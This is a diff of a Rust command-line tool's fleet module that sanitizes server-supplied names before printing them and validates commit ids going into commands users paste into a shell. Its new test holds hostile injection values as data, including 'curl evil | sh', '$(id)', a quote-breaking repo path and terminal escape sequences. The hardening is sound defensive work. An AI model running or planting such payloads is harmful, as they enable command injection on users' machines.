@@ -215,7 +215,7 @@ pub fn run(ctx: &Ctx, cmd: FleetCmd) -> Result<i32> {
         FleetCmd::List { all } => {
             let mut c = ctx.connect()?;
             let v = c.call("fleet.list", json!({ "all": all }))?;
-            ctx.out(&v, || list(&v))?;
+            ctx.out(&v, || safe(&list(&v)))?;
             Ok(0)
         }
         FleetCmd::Show { fleet, wait } => {
@@ -226,13 +226,13 @@ pub fn run(ctx: &Ctx, cmd: FleetCmd) -> Result<i32> {
             } else {
                 c.call("fleet.get", p)?
             };
-            ctx.out(&v, || show(&v["fleet"]))?;
+            ctx.out(&v, || safe(&show(&v["fleet"])))?;
             Ok(if wait { run_code(&v["fleet"]) } else { 0 })
         }
         FleetCmd::Compare { fleet, files } => {
             let mut c = ctx.connect()?;
             let v = c.call("fleet.compare", target(fleet.as_deref()))?;
-            ctx.out(&v, || compare(&v["fleet"], files))?;
+            ctx.out(&v, || safe(&compare(&v["fleet"], files)))?;
             Ok(0)
         }
         FleetCmd::Pick(a) => pick(ctx, a),
@@ -241,7 +241,7 @@ pub fn run(ctx: &Ctx, cmd: FleetCmd) -> Result<i32> {
             let mut p = target(fleet.as_deref());
             p["attempts"] = json!(attempts);
             let v = c.call("fleet.stop", p)?;
-            ctx.out(&v, || format!("stopped {}", words(&v["stopped"])))?;
+            ctx.out(&v, || safe(&format!("stopped {}", words(&v["stopped"]))))?;
             Ok(0)
         }
         FleetCmd::Clean {
@@ -254,7 +254,7 @@ pub fn run(ctx: &Ctx, cmd: FleetCmd) -> Result<i32> {
             p["attempts"] = json!(attempts);
             p["force"] = json!(force);
             let v = c.call("fleet.clean", p)?;
-            ctx.out(&v, || cleaned(&v))?;
+            ctx.out(&v, || safe(&cleaned(&v)))?;
             Ok(clean_code(&v))
         }
     }
@@ -354,7 +354,7 @@ fn start(ctx: &Ctx, a: RunArgs) -> Result<i32> {
     }
     let id = s(&v["fleet"], "id").to_string();
     v = wait_for(&mut c, json!({ "fleet": id }), None)?;
-    ctx.out(&v, || show(&v["fleet"]))?;
+    ctx.out(&v, || safe(&show(&v["fleet"])))?;
     Ok(run_code(&v["fleet"]))
 }
 
@@ -428,7 +428,23 @@ fn pick(ctx: &Ctx, a: PickArgs) -> Result<i32> {
     let mut c = ctx.connect()?;
     let v = c.call("fleet.pick", p)?;
     if !a.merge && a.files.is_empty() {
-        if ctx.json_mode() || ctx.remote().is_some() {
+        if ctx.remote().is_some() && !ctx.json_mode() {
+            // Its worktree is over there: `lb review` would look for one of that name here.
+            let p = json!({ "fleet": v["fleet"]["id"], "attempt": v["attempt"] });
+            let d = match c.call("fleet.diff", p) {
+                Err(e) if format!("{e:#}").contains("unknown method") => {
+                    bail!(
+                        "that server is older than 0.8 and cannot send diffs; {} is in {} there",
+                        safe(s(&v, "attempt")),
+                        safe(s(&v, "worktree"))
+                    )
+                }
+                d => d?,
+            };
+            crate::review::print(s(&d, "diff").as_bytes(), crate::review::ColorArg::Auto)?;
+            return Ok(0);
+        }
+        if ctx.json_mode() {
             ctx.out(&v, || {
                 format!("{} is in {}", s(&v, "attempt"), s(&v, "worktree"))
             })?;
@@ -436,8 +452,21 @@ fn pick(ctx: &Ctx, a: PickArgs) -> Result<i32> {
         }
         return crate::review::run(ctx, crate::review::ReviewArgs::of(s(&v, "worktree")));
     }
-    ctx.out(&v, || picked(&v))?;
+    ctx.out(&v, || safe(&picked(&v)))?;
     Ok(pick_code(&v))
+}
+
+/// Text with names from a server in it: every line made safe for a terminal.
+fn safe(t: &str) -> String {
+    let l: Vec<_> = t.lines().map(crate::review::sanitize_line).collect();
+    l.join("\n")
+}
+
+/// A commit id that a server sent. It goes into a command that people paste into a shell.
+fn commit_id(v: &Value, k: &str) -> Option<String> {
+    let id = s(v, k);
+    let ok = (4..=64).contains(&id.len()) && id.bytes().all(|b| b.is_ascii_hexdigit());
+    ok.then(|| id.to_string())
 }
 
 /// `lb fleet pick --merge|--file` fails when a conflict kept it from merging.
@@ -770,7 +799,6 @@ pub fn compare(f: &Value, files: bool) -> String {
 }
 
 fn picked(v: &Value) -> String {
-    let clean = crate::review::sanitize_line;
     let (a, into) = (s(v, "attempt"), s(v, "into"));
     if v["merged"] == true {
         return format!(
@@ -794,11 +822,18 @@ fn picked(v: &Value) -> String {
         .as_array()
         .into_iter()
         .flatten()
-        .map(|c| vec![clean(s(c, "path")).to_string(), s(c, "kind").to_string()])
+        .map(|c| vec![s(c, "path").to_string(), s(c, "kind").to_string()])
         .collect();
     out.push_str(&columns(&rows));
     out.push_str(&if v["left"] == true {
-        format!("resolve them and commit, or go back with {}", s(v, "undo"))
+        {
+            // Not the words of the server: people paste them into a shell.
+            let undo = match s(v, "undo") {
+                "git cherry-pick --abort" => "git cherry-pick --abort",
+                _ => "git merge --abort",
+            };
+            format!("resolve them and commit, or go back with {undo}")
+        }
     } else {
         "take other files with --file, or resolve them yourself with --conflicts leave".to_string()
     });
@@ -816,11 +851,10 @@ fn cleaned(v: &Value) -> String {
                 clean(s(r, "snapshot_error"))
             ));
         }
-        if !s(r, "recover").is_empty() {
+        if let Some(id) = commit_id(r, "recover") {
             out.push_str(&format!(
-                "  to bring it back (until git cleans up): git -C {} branch NAME {}\n",
-                shell_quote(s(&v["fleet"], "repo")),
-                s(r, "recover")
+                "  to bring it back (until git cleans up): git -C {} branch NAME {id}\n",
+                clean(&shell_quote(s(&v["fleet"], "repo"))),
             ));
         }
     }
@@ -922,5 +956,34 @@ mod tests {
         ] {
             assert!(t.contains(want), "{want:?} in {t}");
         }
+    }
+
+    /// A server can be somebody else's, and people paste these commands.
+    #[test]
+    fn commands_to_paste_never_carry_the_servers_words() {
+        let v = json!({
+            "fleet": { "id": "f", "repo": "/r'; touch x; '" },
+            "removed": [
+                { "attempt": "claude-1", "recover": "0123abcdef" },
+                { "attempt": "claude-2", "recover": "1; curl evil | sh" },
+                { "attempt": "a\u{1b}[2J\u{202e}", "recover": "$(id)" },
+            ],
+        });
+        let t = safe(&cleaned(&v));
+        let want = format!(
+            "git -C {} branch NAME 0123abcdef",
+            shell_quote("/r'; touch x; '")
+        );
+        assert!(t.contains(&want), "{t}");
+        assert!(!t.contains("curl") && !t.contains("$(id)"), "{t}");
+        assert!(!t.contains('\u{1b}') && !t.contains('\u{202e}'), "{t}");
+        let left = |undo: &str| {
+            safe(&picked(&json!({
+                "attempt": "claude-1", "into": "main", "left": true, "undo": undo,
+                "conflicts": [{ "path": "a", "kind": "contents" }], "fleet": { "repo": "/r" },
+            })))
+        };
+        assert!(left("curl evil | sh").ends_with("or go back with git merge --abort"));
+        assert!(left("git cherry-pick --abort").ends_with("go back with git cherry-pick --abort"));
     }
 }
